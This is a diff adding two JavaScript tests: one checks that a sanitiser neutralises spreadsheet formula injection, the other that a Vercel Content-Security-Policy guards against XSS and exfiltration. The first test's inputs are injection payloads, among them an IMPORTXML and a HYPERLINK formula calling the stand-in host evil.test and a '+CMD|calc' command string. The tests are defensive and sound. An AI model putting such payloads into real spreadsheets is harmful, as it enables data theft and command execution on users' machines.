@@ -169,3 +169,33 @@ test('integrations.js caches read actions and clears cache after writes', async 
     globalThis.fetch = originalFetch;
   }
 });
+
+test('safeSheetValue_ blocks all spreadsheet formula prefixes while keeping plain negative numbers', async () => {
+  const vm = await import('node:vm');
+  const ctx = {};
+  vm.createContext(ctx);
+  vm.runInContext(fs.readFileSync(path.join(repoRoot, 'Database.gs'), 'utf8'), ctx);
+  assert.equal(ctx.safeSheetValue_('=IMPORTXML("https://evil.test","//a")'), "'=IMPORTXML(\"https://evil.test\",\"//a\")");
+  assert.equal(ctx.safeSheetValue_('+CMD|calc'), "'+CMD|calc");
+  assert.equal(ctx.safeSheetValue_('@SUM(1,2)'), "'@SUM(1,2)");
+  assert.equal(ctx.safeSheetValue_('-HYPERLINK("https://evil.test")'), "'-HYPERLINK(\"https://evil.test\")");
+  assert.equal(ctx.safeSheetValue_('\t=1+1'), "'\t=1+1");
+  assert.equal(ctx.safeSheetValue_('\r=1+1'), "'\r=1+1");
+  assert.equal(ctx.safeSheetValue_('-125.50'), '-125.50');
+  assert.equal(ctx.safeSheetValue_('Normal Customer'), 'Normal Customer');
+});
+
+test('vercel.json enforces strict CSP against XSS and data exfiltration plus no-cache HTML', () => {
+  const vercel = JSON.parse(fs.readFileSync(path.join(repoRoot, 'frontend/vercel.json'), 'utf8'));
+  const rootHeaders = vercel.headers.find((r) => r.source === '/(.*)');
+  const csp = rootHeaders.headers.find((h) => h.key === 'Content-Security-Policy')?.value || '';
+  assert.match(csp, /default-src 'self'/);
+  assert.match(csp, /script-src 'self'/);
+  assert.match(csp, /connect-src 'self'/);
+  assert.match(csp, /form-action 'self'/);
+  assert.match(csp, /frame-ancestors 'none'/);
+  assert.match(csp, /object-src 'none'/);
+  const htmlRule = vercel.headers.find((r) => r.source === '/index.html');
+  assert.match(htmlRule.headers.find((h) => h.key === 'Cache-Control').value, /no-store/);
+  assert.ok(!vercel.rewrites[0].source.startsWith('/(.*)'), 'SPA rewrite must exclude /assets and /api');
+});
